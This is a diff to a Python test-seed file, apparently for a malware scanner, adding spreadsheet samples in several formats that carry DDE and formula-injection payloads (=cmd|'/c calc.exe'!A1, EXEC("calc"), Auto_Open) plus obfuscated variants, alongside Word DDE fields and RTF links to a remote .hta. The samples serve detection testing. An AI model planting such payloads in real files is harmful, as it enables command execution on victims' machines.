@@ -15,9 +15,9 @@ from zscan.yara_engine import YaraEngine
 from odd_zips import DAMAGED, ODD
 from samples import (EICAR, NEW_MONIKER, PACKAGE_CLSID, STDOLELINK_CLSID, benign_pe, build_cfb, build_docx, build_elf,
                      build_eml, build_jpeg, build_mbox, build_mp4, build_msg, build_png, build_ppt, build_tnef,
-                     build_word97, composite_moniker, equation_native, equation_object, field_runs, field_simple,
-                     file_moniker, item_moniker, link_object, mail_message, make_tar, make_zip, moniker, msg_tree,
-                     object_stream, ole10_native, ole1_link, ole1_object, package_object, packed_like_pe,
+                     build_word97, build_workbook, composite_moniker, equation_native, equation_object, excel_2003_xml,
+                     field_runs, field_simple, file_moniker, item_moniker, link_object, mail_message, make_tar, make_zip,
+                     moniker, msg_tree, object_stream, ole10_native, ole1_link, ole1_object, package_object, packed_like_pe,
                      pdf_attachment, pdf_document, pdf_stream, rtf_object, url_moniker)
 
 # An equation: a LINE holding a matrix of one cell and an embellished character.
@@ -28,6 +28,15 @@ MTEF = bytes.fromhex("0301010300" "0a01" "050000000101000000" "0102836100" "00" 
 WORD_FIELDS = (field_runs("DDEAUTO ", field_runs("QUOTE 99 109 100", result="cmd"), ' "/c calc"', dirty=True)
                + '<!-- <w:fldChar w:fldCharType="begin"/> --><w:r><w:instrText><![CDATA[<w:t>]]>&#68;&amp;'
                + "</w:instrText></w:r>" + field_simple('DDE excel "C:\\\\a.xlsx"', result="x"))
+
+# What goes in a workbook with links and macros, in whatever format, and in the text files Excel opens as one.
+WORKBOOK = ([("Sheet1", 0, "worksheet"), ("Macro1", 2, "macrosheet")], ["Auto_Open", "Rates"], [("cmd", "/c calc.exe"), ("MT4", "BID")])
+SHEETS_AS_TEXT = {
+    "a.csv": b"Name;Total\r\nBob,=cmd|'/c calc.exe'!A1\r\n\"a \"\"b\"\"\",\"=1+DDE(\"\"cmd\"\";\"\"/c calc\"\";\"\"a\"\")\"\r\n",
+    "b.slk": b"ID;PWXL;N;E\nO;L;E\nNN;NAuto_Open;ER1C1\nC;Y1;K0;EEXEC(\"calc\")\nC;Y2;K\"a;;b\";ECMD|'/c \x1b&1lc'!A0\nE\n",
+    "c.xls": b"<table><tr><td>=cmd|'/c calc'!A1</td><td x:fmla='=a|&#39;b&#39;!c'>&#61;x&#124;y!z</td></tr></table>",
+    "d.xml": excel_2003_xml("cmd|/c calc.exe", "=cmd|'/c calc.exe'!A1"),
+}
 
 SEEDS = {
     "pe": benign_pe(),
@@ -75,6 +84,11 @@ SEEDS = {
     "rtf-links": rtf_object(ole1_object("OLE2Link", build_cfb(dict(link_object(url_moniker("http://192.0.2.1/a.hta"))),
                                                               root_clsid=STDOLELINK_CLSID)), "Word.Document.8")
                  + rtf_object(ole1_link("Excel.Sheet.8", "\\\\192.0.2.1\\s\\b.xls", "Sheet1")),
+    "xls": build_workbook("xls", *WORKBOOK),
+    "xls-95": build_workbook("xls5", *WORKBOOK),
+    "xlsm": build_workbook("xlsm", *WORKBOOK),
+    "xlsb": build_workbook("xlsb", *WORKBOOK),
+    "sheets-as-text": make_zip(SHEETS_AS_TEXT, 0),
     "docx-dde": build_docx(WORD_FIELDS),
     "word-xml-dde": ('<?xml version="1.0"?><?mso-application progid="Word.Document"?><w:wordDocument xmlns:w="http://'
                      'schemas.microsoft.com/office/word/2003/wordml"><w:body><w:p>' + WORD_FIELDS
